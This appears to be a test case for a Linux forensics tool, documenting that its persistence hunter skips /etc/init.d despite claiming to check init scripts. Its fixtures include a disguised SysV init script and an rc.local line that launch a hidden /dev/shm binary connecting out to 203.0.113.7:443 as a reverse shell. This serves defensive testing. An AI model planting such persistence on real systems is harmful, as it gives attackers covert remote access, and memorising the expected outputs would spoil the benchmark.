@@ -1,0 +1,91 @@
+# Matrix case P2049-189: the SDK reference Camel serves as the camel-sdk-core
+# resource says HuntPersistenceAsync covers "rc.local, init"
+# (docs/Camel.core.md 702-703), and step 3 of the workflow is commented
+# "rc.local & init scripts", but it reads only etc/rc.local
+# (LinuxAnalysisWorkflow.Persistence.cs 68-75); etc/init.d is never read.
+# Here a SysV init script that starts a reverse shell from /dev/shm is not
+# reported ("Nothing stood out."), while the same command in rc.local is
+# scored suspicious.
+case_id: P2049-189
+problem: P2049
+server: camel
+variant: camel-63f4cb2
+commit: 63f4cb2e26a2469a35f847bee607516cf6184e91
+display: multi-call
+level: mcp
+realism: common
+realism_ko: "공격자가 /etc/init.d에 시작 스크립트를 넣어 지속성을 얻는 것은 오래된 흔한 수법이다. SysV init 스크립트는 systemd 배포판에서도 그대로 동작한다."
+coverage: full
+summary: >-
+  HuntPersistenceAsync, documented as covering "rc.local, init", reads only
+  etc/rc.local: an /etc/init.d script that starts a /dev/shm binary
+  connecting to 203.0.113.7:443 is not listed and the result says "Collected
+  1 persistence point(s); 0 scored suspicious. Nothing stood out.", while
+  the same command placed in rc.local is scored suspicious.
+summary_ko: "`HuntPersistenceAsync`는 init 스크립트도 본다고 설명하지만 /etc/init.d를 읽지 않는다. init.d에 심은 리버스 셸이 빠지고 \"Nothing stood out.\"이 나왔다."
+symptom_ko: "/etc/init.d/sysupdate는 /dev/shm의 파일을 203.0.113.7:443으로 연결하게 띄운다. 결과에는 rc.local의 `exit 0` 한 줄만 있다. 메시지는 \"0 scored suspicious. Nothing stood out.\"이다. 같은 명령을 rc.local에 두면 점수 5로 의심 항목에 오른다."
+expected_ko: "설명대로 /etc/init.d 스크립트도 읽어 점수를 매겨야 한다. 읽지 않는다면 설명에서 init을 빼야 한다."
+impact_ko: "모델은 설명을 믿고 init 스크립트까지 확인했다고 볼 수 있다. init.d에 심은 백도어를 놓치고 지속성 흔적이 없다고 보고할 수 있다."
+setup_ko: "리눅스 웹 서버의 루트 폴더를 두었다. /etc/rc.local은 기본 내용이고, /etc/init.d/sysupdate에 리버스 셸을 띄우는 시작 스크립트를 넣었다. 비교용 폴더에는 같은 명령을 rc.local에 넣었다."
+fixture:
+  - path: web01/etc/rc.local
+    mode: "755"
+    text: |
+      #!/bin/sh -e
+      #
+      # rc.local
+      #
+      # This script is executed at the end of each multiuser runlevel.
+      exit 0
+  - path: web01/etc/init.d/sysupdate
+    mode: "755"
+    text: |
+      #!/bin/sh
+      ### BEGIN INIT INFO
+      # Provides:          sysupdate
+      # Required-Start:    $network $remote_fs
+      # Required-Stop:     $network $remote_fs
+      # Default-Start:     2 3 4 5
+      # Default-Stop:      0 1 6
+      # Short-Description: System update service
+      ### END INIT INFO
+      case "$1" in
+        start)
+          nohup /dev/shm/.kworker -c 203.0.113.7:443 >/dev/null 2>&1 &
+          ;;
+      esac
+      exit 0
+  - path: control/etc/rc.local
+    mode: "755"
+    text: |
+      #!/bin/sh -e
+      nohup /dev/shm/.kworker -c 203.0.113.7:443 >/dev/null 2>&1 &
+      exit 0
+steps:
+  - resource: camel://sdk/core
+    note_ko: "SDK 문서의 `HuntPersistenceAsync` 설명"
+  - tool: Execute
+    note_ko: "결함 호출: init.d 백도어가 있는 루트에서 지속성 탐색"
+    args:
+      script: |
+        const r = await LinuxAnalysisWorkflow.HuntPersistenceAsync("${EVIDENCE}/web01");
+        log(JSON.stringify(r));
+  - tool: Execute
+    note_ko: "비교: 같은 명령을 rc.local에 둔 루트"
+    args:
+      script: |
+        const r = await LinuxAnalysisWorkflow.HuntPersistenceAsync("${EVIDENCE}/control");
+        log(JSON.stringify(r));
+expect:
+  - step: 1
+    note_ko: "문서는 rc.local과 init을 본다고 적는다"
+    contains: "rc.local, init, shell rc"
+  - step: 2
+    note_ko: "init.d 백도어가 있는데 \"Nothing stood out.\"이다"
+    contains: "Collected 1 persistence point(s); 0 scored suspicious. Nothing stood out."
+  - step: 2
+    note_ko: "결과에 init.d 스크립트가 없다"
+    not_contains: "init.d"
+  - step: 3
+    note_ko: "같은 명령이 rc.local에 있으면 의심 항목이 된다"
+    contains: "1 scored suspicious. Top: rc-local"
